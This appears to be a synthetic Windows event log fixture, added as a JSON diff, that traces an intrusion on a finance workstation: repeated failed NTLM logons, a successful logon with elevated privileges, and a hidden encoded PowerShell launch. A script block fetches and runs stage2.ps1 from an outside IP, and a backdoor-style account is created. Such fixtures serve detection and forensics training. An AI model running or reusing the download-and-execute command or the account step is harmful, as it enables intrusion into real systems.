@@ -1,0 +1,129 @@
+[
+  {
+    "TimeCreated": "/Date(1795856531000)/",
+    "Id": 4625,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184201,
+    "KeywordsDisplayNames": ["Audit Failure"],
+    "Message": "An account failed to log on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Type:\t\t\t3\n\nAccount For Which Logon Failed:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\nFailure Information:\n\tFailure Reason:\t\tUnknown user name or bad password.\n\tStatus:\t\t\t0xC000006D\n\tSub Status:\t\t0xC000006A\n\nProcess Information:\n\tCaller Process ID:\t0x0\n\tCaller Process Name:\t-\n\nNetwork Information:\n\tWorkstation Name:\tKALI-01\n\tSource Network Address:\t198.51.100.23\n\tSource Port:\t\t51344\n\nDetailed Authentication Information:\n\tLogon Process:\t\tNtLmSsp\n\tAuthentication Package:\tNTLM"
+  },
+  {
+    "TimeCreated": "/Date(1795856534000)/",
+    "Id": 4625,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184202,
+    "KeywordsDisplayNames": ["Audit Failure"],
+    "Message": "An account failed to log on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Type:\t\t\t3\n\nAccount For Which Logon Failed:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\nFailure Information:\n\tFailure Reason:\t\tUnknown user name or bad password.\n\tStatus:\t\t\t0xC000006D\n\tSub Status:\t\t0xC000006A\n\nNetwork Information:\n\tWorkstation Name:\tKALI-01\n\tSource Network Address:\t198.51.100.23\n\tSource Port:\t\t51352\n\nDetailed Authentication Information:\n\tLogon Process:\t\tNtLmSsp\n\tAuthentication Package:\tNTLM"
+  },
+  {
+    "TimeCreated": "/Date(1795856537000)/",
+    "Id": 4625,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184203,
+    "KeywordsDisplayNames": ["Audit Failure"],
+    "Message": "An account failed to log on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Type:\t\t\t3\n\nAccount For Which Logon Failed:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\nFailure Information:\n\tFailure Reason:\t\tUnknown user name or bad password.\n\tStatus:\t\t\t0xC000006D\n\tSub Status:\t\t0xC000006A\n\nNetwork Information:\n\tWorkstation Name:\tKALI-01\n\tSource Network Address:\t198.51.100.23\n\tSource Port:\t\t51360\n\nDetailed Authentication Information:\n\tLogon Process:\t\tNtLmSsp\n\tAuthentication Package:\tNTLM"
+  },
+  {
+    "TimeCreated": "/Date(1795856540000)/",
+    "Id": 4625,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184204,
+    "KeywordsDisplayNames": ["Audit Failure"],
+    "Message": "An account failed to log on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Type:\t\t\t3\n\nAccount For Which Logon Failed:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\tadministrator\n\tAccount Domain:\t\tCORP\n\nFailure Information:\n\tFailure Reason:\t\tUnknown user name or bad password.\n\tStatus:\t\t\t0xC000006D\n\tSub Status:\t\t0xC000006A\n\nNetwork Information:\n\tWorkstation Name:\tKALI-01\n\tSource Network Address:\t198.51.100.23\n\tSource Port:\t\t51371\n\nDetailed Authentication Information:\n\tLogon Process:\t\tNtLmSsp\n\tAuthentication Package:\tNTLM"
+  },
+  {
+    "TimeCreated": "/Date(1795856543000)/",
+    "Id": 4625,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184205,
+    "KeywordsDisplayNames": ["Audit Failure"],
+    "Message": "An account failed to log on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Type:\t\t\t3\n\nAccount For Which Logon Failed:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\nFailure Information:\n\tFailure Reason:\t\tUnknown user name or bad password.\n\tStatus:\t\t\t0xC000006D\n\tSub Status:\t\t0xC000006A\n\nNetwork Information:\n\tWorkstation Name:\tKALI-01\n\tSource Network Address:\t198.51.100.23\n\tSource Port:\t\t51388\n\nDetailed Authentication Information:\n\tLogon Process:\t\tNtLmSsp\n\tAuthentication Package:\tNTLM"
+  },
+  {
+    "TimeCreated": "/Date(1795856551000)/",
+    "Id": 4624,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184206,
+    "KeywordsDisplayNames": ["Audit Success"],
+    "Message": "An account was successfully logged on.\n\nSubject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nLogon Information:\n\tLogon Type:\t\t3\n\tRestricted Admin Mode:\t-\n\tVirtual Account:\t\tNo\n\tElevated Token:\t\tYes\n\nNew Logon:\n\tSecurity ID:\t\tS-1-5-21-3623811015-3361044348-30300820-1104\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\tLogon ID:\t\t0x8A3F21\n\nProcess Information:\n\tProcess ID:\t\t0x0\n\tProcess Name:\t\t-\n\nNetwork Information:\n\tWorkstation Name:\tKALI-01\n\tSource Network Address:\t198.51.100.23\n\tSource Port:\t\t51402\n\nDetailed Authentication Information:\n\tLogon Process:\t\tNtLmSsp\n\tAuthentication Package:\tNTLM"
+  },
+  {
+    "TimeCreated": "/Date(1795856552000)/",
+    "Id": 4672,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184207,
+    "KeywordsDisplayNames": ["Audit Success"],
+    "Message": "Special privileges assigned to new logon.\n\nSubject:\n\tSecurity ID:\t\tS-1-5-21-3623811015-3361044348-30300820-1104\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\tLogon ID:\t\t0x8A3F21\n\nPrivileges:\t\tSeDebugPrivilege\n\t\t\tSeBackupPrivilege\n\t\t\tSeImpersonatePrivilege"
+  },
+  {
+    "TimeCreated": "/Date(1795856747000)/",
+    "Id": 4688,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184231,
+    "KeywordsDisplayNames": ["Audit Success"],
+    "Message": "A new process has been created.\n\nCreator Subject:\n\tSecurity ID:\t\tS-1-5-21-3623811015-3361044348-30300820-1104\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\tLogon ID:\t\t0x8A3F21\n\nTarget Subject:\n\tSecurity ID:\t\tS-1-0-0\n\tAccount Name:\t\t-\n\tAccount Domain:\t\t-\n\tLogon ID:\t\t0x0\n\nProcess Information:\n\tNew Process ID:\t\t0x1f4c\n\tNew Process Name:\tC:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\n\tToken Elevation Type:\t%%1937\n\tMandatory Label:\t\tS-1-16-12288\n\tCreator Process ID:\t0x1a2c\n\tCreator Process Name:\tC:\\Windows\\System32\\cmd.exe\n\tProcess Command Line:\tpowershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+  },
+  {
+    "TimeCreated": "/Date(1795856749000)/",
+    "Id": 4104,
+    "LevelDisplayName": "Warning",
+    "ProviderName": "Microsoft-Windows-PowerShell",
+    "LogName": "Microsoft-Windows-PowerShell/Operational",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 9021,
+    "KeywordsDisplayNames": [],
+    "Message": "Creating Scriptblock text (1 of 1):\nIEX (New-Object Net.WebClient).DownloadString('http://203.0.113.80/stage2.ps1')\n\nScriptBlock ID: 6d7c1a44-3f0e-4b8e-9a51-2f1c7d0b9e12\nPath: "
+  },
+  {
+    "TimeCreated": "/Date(1795857123000)/",
+    "Id": 4720,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184260,
+    "KeywordsDisplayNames": ["Audit Success"],
+    "Message": "A user account was created.\n\nSubject:\n\tSecurity ID:\t\tS-1-5-21-3623811015-3361044348-30300820-1104\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\tLogon ID:\t\t0x8A3F21\n\nNew Account:\n\tSecurity ID:\t\tS-1-5-21-3623811015-3361044348-30300820-1190\n\tAccount Name:\t\tsvc_backup2\n\tAccount Domain:\t\tCORP"
+  },
+  {
+    "TimeCreated": "2026-11-28T09:30:00.0000000+00:00",
+    "Id": 4634,
+    "LevelDisplayName": "Information",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "LogName": "Security",
+    "MachineName": "WS-FIN-01.corp.example",
+    "RecordId": 184301,
+    "KeywordsDisplayNames": ["Audit Success"],
+    "Message": "An account was logged off.\n\nSubject:\n\tSecurity ID:\t\tS-1-5-21-3623811015-3361044348-30300820-1104\n\tAccount Name:\t\tjsmith\n\tAccount Domain:\t\tCORP\n\tLogon ID:\t\t0x8A3F21\n\nLogon Type:\t\t\t3"
+  },
+  {
+    "Id": 4625,
+    "MachineName": "WS-FIN-02.corp.example",
+    "ProviderName": "Microsoft-Windows-Security-Auditing",
+    "RecordId": 77120
+  }
+]
